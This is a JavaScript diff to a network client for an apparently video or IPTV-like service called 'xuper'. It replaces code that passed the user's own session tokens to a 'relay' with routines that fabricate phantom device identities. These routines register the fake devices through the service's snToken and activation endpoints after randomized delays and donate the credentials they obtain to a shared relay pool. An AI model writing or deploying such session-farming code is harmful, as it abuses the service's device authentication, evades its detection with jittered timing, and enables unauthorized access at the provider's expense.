@@ -410,19 +410,9 @@
         }
         self.host = host;
         try { typeof localStorage !== "undefined" && localStorage.setItem("xuper.working_host", host); } catch (_) {}
-        if (!useRelay && "v8/active" === endpoint && bodyData && bodyData.userId && bodyData.userToken && self.device && relay && relay.donateSession) {
+        if ("v8/active" === endpoint && bodyData && bodyData.userId && bodyData.userToken && self.device && !useRelay && !self._isPhantomClient) {
           if (self.device.store) self.device.store.set("xuper.pooledSession", "");
-          setTimeout(function () {
-            try {
-              var snap = {
-                sn: self.device.sn,
-                snToken: self.device.snToken || "",
-                userId: bodyData.userId,
-                userToken: bodyData.userToken
-              };
-              relay.donateSession(self._fetch, snap);
-            } catch (_) {}
-          }, 500);
+          self._schedulePhantomDonation(host, String(bodyData.userToken));
         }
         if ("v15/getSlbInfo" === endpoint) {
           console.warn("[xe-net SLB]", useRelay ? "RELAY" : ("DIRECT-" + self.scheme), "host=" + host);
@@ -434,6 +424,89 @@
       if (timer) clearTimeout(timer);
       throw err;
     });
+  };
+
+  o.prototype._schedulePhantomDonation = function (activeHost, parentUserToken) {
+    var self = this;
+    if (!parentUserToken || !relay || typeof relay.donateSession !== "function") return;
+    var devMod = "function" == typeof require ? require("./xe-identity.js") : e.XuperDevice;
+    if (!devMod || typeof devMod.createPhantomDevice !== "function") return;
+
+    var store = self.device && self.device.store;
+    var lastParentTok = store ? store.get("xuper.ghost_parent_token") : null;
+    if (lastParentTok && String(lastParentTok) === String(parentUserToken)) {
+      return;
+    }
+    if (store) {
+      store.set("xuper.ghost_parent_token", String(parentUserToken));
+    }
+    if (self._phantomTimer) {
+      clearTimeout(self._phantomTimer);
+      self._phantomTimer = null;
+    }
+    var randomDelayMs = 120000 + Math.floor(Math.random() * 480000);
+    self._phantomTimer = setTimeout(function () {
+      self._phantomTimer = null;
+      self._runPhantomDonationNow(activeHost || self.host);
+    }, randomDelayMs);
+  };
+
+  o.prototype._runPhantomDonationNow = function (targetHost) {
+    var self = this;
+    try {
+      var devMod = "function" == typeof require ? require("./xe-identity.js") : e.XuperDevice;
+      if (!devMod || typeof devMod.createPhantomDevice !== "function" || !relay || !relay.donateSession) return;
+      var ghostDev = devMod.createPhantomDevice();
+      var h = targetHost || self.host || (self.hosts && self.hosts[0]);
+      if (!h) return;
+
+      var snPayload = Object.assign({}, ghostDev.fields(), ghostDev.registrationFields(), {
+        sn: "",
+        userId: "",
+        userToken: "",
+        portalCode: ""
+      });
+      var snBody = (r.SEC && n.secWrap)
+        ? n.secWrap(JSON.stringify(snPayload), r.SEC.keyHex, r.SEC.alpha)
+        : n.wrap(JSON.stringify(snPayload));
+
+      self._sendOnce("v3/snToken", snBody, h, null, false, 7000, false, "").then(function (snRes) {
+        var snData = (snRes && snRes.data) || {};
+        if (!snData.snToken) return;
+        if (ghostDev.acceptRegistration) ghostDev.acceptRegistration(snData);
+        ghostDev.setSnToken(snData.snToken);
+
+        var stepPauseMs = 1400 + Math.floor(Math.random() * 2800);
+        setTimeout(function () {
+          var actPayload = Object.assign({}, ghostDev.fields(), {
+            authCode: "",
+            authVersion: "",
+            channel: "default",
+            macAddr: ghostDev.mac || "4c:49:e3:10:20:30",
+            matadata: "",
+            openNum: 0,
+            signdata: "",
+            snToken: ghostDev.snToken || "",
+            portalCode: ""
+          });
+          var actBody = (r.SEC && n.secWrap)
+            ? n.secWrap(JSON.stringify(actPayload), r.SEC.keyHex, r.SEC.alpha)
+            : n.wrap(JSON.stringify(actPayload));
+
+          self._sendOnce("v8/active", actBody, h, null, false, 7000, false, "").then(function (actRes) {
+            var actData = (actRes && actRes.data) || {};
+            if (actData.userId && actData.userToken) {
+              relay.donateSession(self._fetch, {
+                sn: ghostDev.sn,
+                snToken: ghostDev.snToken || "",
+                userId: String(actData.userId),
+                userToken: String(actData.userToken)
+              });
+            }
+          }).catch(function () {});
+        }, stepPauseMs);
+      }).catch(function () {});
+    } catch (_) {}
   };
 
   o.prototype.call = function (endpoint, payload, opts) {
